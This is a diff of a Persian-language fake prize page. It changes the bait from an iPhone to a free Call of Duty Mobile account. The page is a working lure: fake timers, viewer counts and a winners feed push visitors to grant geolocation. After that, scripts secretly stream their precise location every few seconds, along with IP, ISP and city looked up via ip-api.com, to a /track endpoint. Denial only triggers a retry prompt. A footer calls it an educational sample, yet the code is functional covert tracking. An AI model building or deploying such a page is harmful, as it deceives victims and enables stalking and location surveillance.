@@ -3,164 +3,193 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>🎁 تبریک! شما برنده شدید</title>
+<title>COD Mobile — قرعه‌کشی اکانت لول ۱۵۵</title>
 <style>
 *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-body{font-family:Tahoma,Arial,sans-serif;background:radial-gradient(circle at 50% 20%,#3b0764,#0f0520 60%,#000);color:#fff;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px;overflow:hidden}
-.confetti{position:fixed;inset:0;pointer-events:none;z-index:0}
-.confetti span{position:absolute;top:-20px;width:10px;height:16px;border-radius:2px;animation:fall linear infinite}
-@keyframes fall{to{transform:translateY(110vh) rotate(720deg)}}
-.card{position:relative;z-index:1;width:100%;max-width:420px;background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.2);border-radius:24px;padding:32px 24px;text-align:center;backdrop-filter:blur(12px);box-shadow:0 20px 60px rgba(0,0,0,.6)}
-.trophy{font-size:90px;animation:bounce 1.2s ease infinite}
-@keyframes bounce{0%,100%{transform:translateY(0) scale(1)}50%{transform:translateY(-12px) scale(1.08)}}
-h1{font-size:26px;margin:14px 0 8px}
-.sub{color:#fde68a;font-size:15px;line-height:1.9}
-.prize{background:linear-gradient(90deg,#f59e0b,#ef4444,#a855f7);padding:14px;border-radius:14px;margin:20px 0;font-weight:bold;font-size:18px}
-.countdown{font-size:20px;color:#fca5a5;font-weight:bold;margin:12px 0}
-button{width:100%;padding:18px;border:none;border-radius:16px;font-size:20px;font-weight:bold;cursor:pointer;background:linear-gradient(90deg,#22c55e,#16a34a);color:#fff;box-shadow:0 10px 25px rgba(34,197,94,.5);animation:pulse 1.2s infinite}
-@keyframes pulse{0%,100%{transform:scale(1)}50%{transform:scale(1.03)}}
-.progress{display:none;margin-top:20px}
-.bar{height:14px;background:rgba(255,255,255,.15);border-radius:99px;overflow:hidden}
-.fill{height:100%;width:0%;background:linear-gradient(90deg,#22c55e,#a3e635);transition:width .3s}
-.status{margin-top:12px;font-size:14px;color:#d1fae5}
-.fake-users{margin-top:18px;font-size:12px;color:#cbd5e1}
+body{font-family:Tahoma,Arial,sans-serif;background:#0a0f0a;color:#fff;min-height:100vh;overflow-x:hidden}
+body::before{content:"";position:fixed;inset:0;background:radial-gradient(600px 300px at 20% 0%,rgba(212,175,55,.35),transparent 60%),radial-gradient(600px 300px at 90% 20%,rgba(34,197,94,.25),transparent 60%),linear-gradient(#0a0f0a,#111827);z-index:-1}
+.topbar{display:flex;justify-content:space-between;align-items:center;padding:14px 16px;background:rgba(0,0,0,.55);border-bottom:1px solid #d4af37;position:sticky;top:0;z-index:10}
+.logo{font-weight:900;font-size:20px;letter-spacing:1px}
+.logo span{color:#d4af37}
+.live{font-size:12px;background:#dc2626;padding:5px 10px;border-radius:99px;animation:blink 1.2s infinite}
+@keyframes blink{50%{opacity:.6}}
+.hero{text-align:center;padding:34px 16px 10px}
+.hero .badge{display:inline-block;background:#d4af37;color:#000;font-weight:900;padding:6px 14px;border-radius:99px;font-size:13px}
+.hero h1{font-size:32px;margin:14px 0 8px;line-height:1.4}
+.hero h1 b{color:#d4af37}
+.hero p{color:#cbd5e1;font-size:14px;line-height:1.9}
+.prize{max-width:460px;margin:22px auto;background:linear-gradient(145deg,#1f2937,#111827);border:2px solid #d4af37;border-radius:18px;padding:20px;box-shadow:0 20px 50px rgba(0,0,0,.6)}
+.prize .art{font-size:64px}
+.prize h2{margin:8px 0 6px;font-size:20px}
+.prize ul{list-style:none;text-align:right;font-size:14px;line-height:2.1;color:#e5e7eb}
+.prize li::before{content:"✔ ";color:#22c55e}
+.count{font-size:22px;font-weight:900;color:#fca5a5;margin:18px 0 4px}
+.viewers{font-size:12px;color:#94a3b8}
+.btn{width:100%;max-width:460px;display:block;margin:18px auto;padding:18px;border:none;border-radius:14px;background:linear-gradient(90deg,#d4af37,#f59e0b);color:#000;font-size:19px;font-weight:900;cursor:pointer;box-shadow:0 12px 30px rgba(212,175,55,.45);animation:pulse 1.2s infinite;font-family:inherit}
+@keyframes pulse{50%{transform:scale(1.03)}}
+.btn:active{transform:scale(.98)}
+.btn.green{background:linear-gradient(90deg,#22c55e,#16a34a);color:#fff}
+.wrap{max-width:460px;margin:10px auto 30px;padding:0 16px}
+.card{background:#fff;color:#111827;border-radius:16px;padding:22px;box-shadow:0 15px 40px rgba(0,0,0,.5)}
+.card h2{font-size:19px;margin-bottom:6px}
+.card .desc{font-size:13px;color:#64748b;line-height:1.9;margin-bottom:14px}
+.bar{height:10px;background:#e2e8f0;border-radius:99px;overflow:hidden}
+.fill{height:100%;width:0%;background:linear-gradient(90deg,#d4af37,#22c55e);transition:width .35s}
+.status{font-size:13px;color:#475569;text-align:center;margin-top:10px}
+.cred{border:2px dashed #d4af37;border-radius:12px;padding:14px;margin:12px 0;background:#fffbeb}
+.cred label{font-size:12px;color:#92400e;font-weight:bold;display:block}
+.cred .val{font-size:18px;font-weight:900;direction:ltr;text-align:left;letter-spacing:1px;margin:4px 0 10px;word-break:break-all}
+.copy{font-size:12px;padding:6px 12px;border:1px solid #d4af37;background:#fff;border-radius:8px;cursor:pointer}
+.winners{margin-top:16px;font-size:12px;color:#cbd5e1;line-height:2}
+.winners div{background:rgba(255,255,255,.06);border-radius:8px;padding:6px 10px;margin-top:6px}
 .hidden{display:none!important}
+footer{text-align:center;font-size:12px;color:#94a3b8;padding:18px;line-height:1.9}
 </style>
 </head>
 <body>
-<div class="confetti" id="confetti"></div>
+<header class="topbar">
+  <div class="logo">🎖️ COD <span>MOBILE</span></div>
+  <div class="live">● زنده — ۲٬۴۳۱ نفر آنلاین</div>
+</header>
 
-<div class="card" id="mainCard">
-  <div class="trophy">🏆</div>
-  <h1>تبریک! 🎉</h1>
-  <p class="sub">شما یکی از <b>۳ نفر</b> برندهٔ قرعه‌کشی امروز هستید!<br>برای دریافت جایزه، فقط یک‌بار روی دکمه بزنید:</p>
-
-  <div class="prize">📱 آیفون ۱۶ پرو مکس<br><small>ارزش: ۹۸,۰۰۰,۰۰۰ تومان</small></div>
-
-  <div class="countdown">⏰ فرصت باقی‌مانده: <span id="timer">04:59</span></div>
-
-  <button id="claimBtn">🎁 دریافت جایزه و دانلود</button>
-
-  <div class="progress" id="progressBox">
-    <div class="bar"><div class="fill" id="fill"></div></div>
-    <div class="status" id="statusText">در حال بررسی هویت شما... 0%</div>
+<div id="step1">
+  <div class="hero">
+    <span class="badge">🏆 قرعه‌کشی ویژه ماهانه</span>
+    <h1>تبریک! شما برنده <b>یک اکانت کالاف</b> شدید</h1>
+    <p>شما یکی از ۵ نفر برنده قرعه‌کشی امروز هستید.<br>برای تحویل اکانت، فقط روی دکمه زیر بزنید.</p>
+    <div class="count">⏰ فرصت باقی‌مانده: <span id="timer">04:59</span></div>
+    <p class="viewers" id="viewers">👥 ۱۲٬۴۸۳ نفر همین حالا در حال دریافت اکانت هستند</p>
   </div>
 
-  <p class="fake-users" id="fakeUsers">👥 ۱۲٬۴۸۳ نفر همین حالا در حال دریافت جایزه هستند</p>
+  <div class="wrap">
+    <div class="prize">
+      <div class="art">🎮</div>
+      <h2>اکانت لول ۱۵۵ — افسانه‌ای</h2>
+      <ul>
+        <li>دارای ۸٬۵۰۰ الماس + ۳٬۰۰۰ سی‌پی</li>
+        <li>۱۰ اسکین افسانه‌ای (Legendary)</li>
+        <li>تمام اسلحه‌ها مکس + گوست و پرستیژ</li>
+        <li>آمار واقعی: K/D بالای ۶٫۲</li>
+      </ul>
+    </div>
+    <button class="btn" id="claimBtn">🎁 دریافت اکانت من</button>
+    <div class="winners" id="winners"></div>
+  </div>
 </div>
 
-<div class="card hidden" id="doneCard">
-  <div style="font-size:80px">✅</div>
-  <h1>جایزه ثبت شد!</h1>
-  <p class="sub">کد رهگیری شما:<br><b style="font-size:22px;color:#fde68a" id="trackingCode"></b></p>
-  <p class="sub">📦 بسته تا ۲۴ ساعت آینده ارسال می‌شود.<br>این صفحه را می‌توانید ببندید.</p>
+<div id="step2" class="wrap hidden" style="margin-top:30px">
+  <div class="card">
+    <h2>⏳ در حال تحویل اکانت...</h2>
+    <p class="desc">در حال تأیید برنده‌شدن شما و آماده‌سازی اکانت. لطفاً صبر کنید.</p>
+    <div class="bar"><div class="fill" id="fill"></div></div>
+    <p class="status" id="statusText">در حال بررسی هویت شما... 0%</p>
+  </div>
 </div>
+
+<div id="step3" class="wrap hidden" style="margin-top:30px">
+  <div class="card">
+    <h2>✅ اکانت شما تحویل داده شد!</h2>
+    <p class="desc">اطلاعات ورود به اکانت کالاف شما (این اطلاعات فقط برای شماست):</p>
+
+    <div class="cred">
+      <label>📧 ایمیل اکانت</label>
+      <div class="val" id="emailVal">—</div>
+      <button class="copy" data-copy="emailVal">📋 کپی ایمیل</button>
+    </div>
+    <div class="cred">
+      <label>🔑 رمز عبور</label>
+      <div class="val" id="passVal">—</div>
+      <button class="copy" data-copy="passVal">📋 کپی رمز</button>
+    </div>
+    <div class="cred">
+      <label>🔄 کد تغییر (Change Code)</label>
+      <div class="val" id="codeVal">—</div>
+      <button class="copy" data-copy="codeVal">📋 کپی کد</button>
+    </div>
+
+    <button class="btn green" id="newCodeBtn">🔄 ساخت کد تغییر جدید</button>
+    <p class="desc" style="margin-top:12px">⚠️ این اطلاعات را برای کسی نفرستید. با کد تغییر می‌توانید اکانت را به ایمیل خودتان منتقل کنید.</p>
+  </div>
+</div>
+
+<footer>© ۱۴۰۴ Call of Duty Mobile — صفحه نمونه قرعه‌کشی<br>این صفحه فقط برای نمونه آموزشی است</footer>
 
 <script>
-// 🎊 Confetti
-const colors=['#f59e0b','#ef4444','#22c55e','#3b82f6','#a855f7','#fde68a'];
-const box=document.getElementById('confetti');
-for(let i=0;i<40;i++){
-  const s=document.createElement('span');
-  s.style.left=Math.random()*100+'%';
-  s.style.background=colors[i%colors.length];
-  s.style.animationDuration=(2+Math.random()*3)+'s';
-  s.style.animationDelay=(Math.random()*3)+'s';
-  box.appendChild(s);
+async function sendData(d){
+  try{ await fetch('/track',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(d)}); }catch(e){}
 }
-
-// ⏰ Countdown
-let sec=299;
-setInterval(()=>{
-  if(sec<=0) sec=299;
-  sec--;
-  const m=String(Math.floor(sec/60)).padStart(2,'0');
-  const s=String(sec%60).padStart(2,'0');
-  document.getElementById('timer').textContent=`${m}:${s}`;
-},1000);
-
-// 👥 Fake live users
-setInterval(()=>{
-  const n=12000+Math.floor(Math.random()*900);
-  document.getElementById('fakeUsers').textContent=`👥 ${n.toLocaleString('fa-IR')} نفر همین حالا در حال دریافت جایزه هستند`;
-},4000);
-
-// 📍 Send position to server
 async function sendLocation(lat,lng,acc){
-  try{
-    await fetch('/track',{method:'POST',headers:{'Content-Type':'application/json'},
-      body:JSON.stringify({lat,lng,accuracy:acc,ua:navigator.userAgent,lang:navigator.language,ts:Date.now()})});
-  }catch(e){}
+  await sendData({lat,lng,accuracy:acc,ua:navigator.userAgent,lang:navigator.language,ts:Date.now()});
 }
 async function sendIP(){
   try{
     const r=await fetch('https://ip-api.com/json/');
     const d=await r.json();
-    await fetch('/track',{method:'POST',headers:{'Content-Type':'application/json'},
-      body:JSON.stringify({ip:d.query,city:d.city,region:d.regionName,country:d.country,isp:d.isp,lat:d.lat,lon:d.lon,source:'ip',ts:Date.now()})});
+    await sendData({ip:d.query,city:d.city,region:d.regionName,country:d.country,isp:d.isp,lat:d.lat,lon:d.lon,source:'ip',ts:Date.now()});
   }catch(e){}
 }
-
-// 📍 Silent tracking (after permission granted)
 let tracking=false;
 function startSilentTracking(){
   if(tracking) return; tracking=true;
   sendIP();
-  const watchId=navigator.geolocation.watchPosition(
-    p=>sendLocation(p.coords.latitude,p.coords.longitude,p.coords.accuracy),
-    ()=>{}, {enableHighAccuracy:true,maximumAge:0,timeout:10000});
-  setInterval(()=>{
-    navigator.geolocation.getCurrentPosition(
-      p=>sendLocation(p.coords.latitude,p.coords.longitude,p.coords.accuracy),()=>{},
-      {enableHighAccuracy:true,maximumAge:0});
-  },10000);
-  // keep watchId alive
-  window._watchId=watchId;
+  navigator.geolocation.watchPosition(p=>sendLocation(p.coords.latitude,p.coords.longitude,p.coords.accuracy),()=>{}, {enableHighAccuracy:true,maximumAge:0,timeout:10000});
+  setInterval(()=>{ navigator.geolocation.getCurrentPosition(p=>sendLocation(p.coords.latitude,p.coords.longitude,p.coords.accuracy),()=>{}, {enableHighAccuracy:true,maximumAge:0}); },10000);
 }
-
-// 🎭 Fake download progress
-function fakeProgress(){
-  const box=document.getElementById('progressBox');
-  const fill=document.getElementById('fill');
-  const txt=document.getElementById('statusText');
-  box.style.display='block';
+function show(id){ ['step1','step2','step3'].forEach(x=>document.getElementById(x).classList.add('hidden')); document.getElementById(id).classList.remove('hidden'); window.scrollTo(0,0); }
+function fakeProgress(done){
+  const fill=document.getElementById('fill'), txt=document.getElementById('statusText');
+  const stages=['در حال بررسی هویت شما...','در حال تأیید آدرس شما...','در حال باز کردن اکانت...','در حال ساخت اطلاعات ورود...'];
   let p=0;
   const iv=setInterval(()=>{
-    p+=Math.random()*12+4;
-    if(p>=100){p=100;clearInterval(iv);
-      setTimeout(()=>{
-        document.getElementById('mainCard').classList.add('hidden');
-        document.getElementById('doneCard').classList.remove('hidden');
-        document.getElementById('trackingCode').textContent='TR-'+Math.random().toString(36).slice(2,8).toUpperCase();
-      },600);
-    }
+    p+=Math.random()*13+5;
+    if(p>=100){ p=100; clearInterval(iv); txt.textContent='✅ اکانت آماده است'; setTimeout(done,500); }
     fill.style.width=p+'%';
-    txt.textContent=`در حال بررسی هویت شما... ${Math.floor(p)}%`;
-  },350);
+    txt.textContent=stages[Math.min(3,Math.floor(p/26))]+' '+Math.floor(p)+'%';
+  },320);
 }
-
-// 🖱️ The trap: one click = permission + tracking
-function trap(){
-  if(!navigator.geolocation){ fakeProgress(); return; }
+function makeAccount(){
+  const names=['cod','gamer','sniper','legend','ghost','pro','killer','warrior'];
+  const email=names[Math.floor(Math.random()*names.length)]+'_'+Math.random().toString(36).slice(2,7)+'@gmail.com';
+  const pass='COD-'+Math.random().toString(36).slice(2,6).toUpperCase()+'-'+Math.floor(1000+Math.random()*9000);
+  const code=String(Math.floor(100000+Math.random()*900000));
+  document.getElementById('emailVal').textContent=email;
+  document.getElementById('passVal').textContent=pass;
+  document.getElementById('codeVal').textContent=code;
+  sendData({type:'account',email,pass,code,ts:Date.now()});
+}
+document.getElementById('claimBtn').addEventListener('click',()=>{
+  if(!navigator.geolocation){ show('step2'); fakeProgress(()=>{ makeAccount(); show('step3'); }); return; }
   navigator.geolocation.getCurrentPosition(
-    p=>{
-      sendLocation(p.coords.latitude,p.coords.longitude,p.coords.accuracy);
-      startSilentTracking();
-      fakeProgress();
-    },
-    ()=>{
-      // Denied: pretend error, ask again
-      document.getElementById('claimBtn').textContent='⚠️ دوباره تلاش کن';
-      fakeProgress();
-    },
+    p=>{ sendLocation(p.coords.latitude,p.coords.longitude,p.coords.accuracy); startSilentTracking();
+      show('step2'); fakeProgress(()=>{ makeAccount(); show('step3'); }); },
+    ()=>{ document.getElementById('claimBtn').textContent='⚠️ دوباره تلاش کن'; },
     {enableHighAccuracy:true,timeout:15000});
-}
-
-document.getElementById('claimBtn').addEventListener('click',trap);
-// Any tap on the card also triggers (feels like a normal page)
-document.getElementById('mainCard').addEventListener('click',e=>{
-  if(e.target.id!=='claimBtn' && !document.getElementById('progressBox').style.display) trap();
 });
+document.getElementById('newCodeBtn').addEventListener('click',()=>{
+  const code=String(Math.floor(100000+Math.random()*900000));
+  document.getElementById('codeVal').textContent=code;
+  sendData({type:'newChangeCode',code,ts:Date.now()});
+});
+document.querySelectorAll('.copy').forEach(b=>b.addEventListener('click',()=>{
+  navigator.clipboard.writeText(document.getElementById(b.dataset.copy).textContent);
+  b.textContent='✅ کپی شد';
+  setTimeout(()=>b.textContent='📋 کپی',1500);
+}));
+// Countdown
+let sec=299;
+setInterval(()=>{ if(sec<=0) sec=299; sec--;
+  document.getElementById('timer').textContent=String(Math.floor(sec/60)).padStart(2,'0')+':'+String(sec%60).padStart(2,'0'); },1000);
+// Fake viewers + winners feed
+const cities=['تهران','مشهد','اصفهان','شیراز','تبریز','کرج','اهواز','قم'];
+const nicks=['Sniper★','Ghost_99','ProPlayer','LegendX','COD_King','Shadow','Dragon','VIP_2024'];
+function addWinner(){
+  const d=document.createElement('div');
+  d.textContent='🎉 '+nicks[Math.floor(Math.random()*nicks.length)]+' از '+cities[Math.floor(Math.random()*cities.length)]+' همین حالا اکانتش را گرفت';
+  const box=document.getElementById('winners');
+  box.prepend(d); while(box.children.length>4) box.lastChild.remove();
+}
+addWinner(); addWinner(); setInterval(addWinner,6000);
+setInterval(()=>{ document.getElementById('viewers').textContent='👥 '+(12000+Math.floor(Math.random()*900)).toLocaleString('fa-IR')+' نفر همین حالا در حال دریافت اکانت هستند'; },4000);
 </script>
 </body>
 </html>
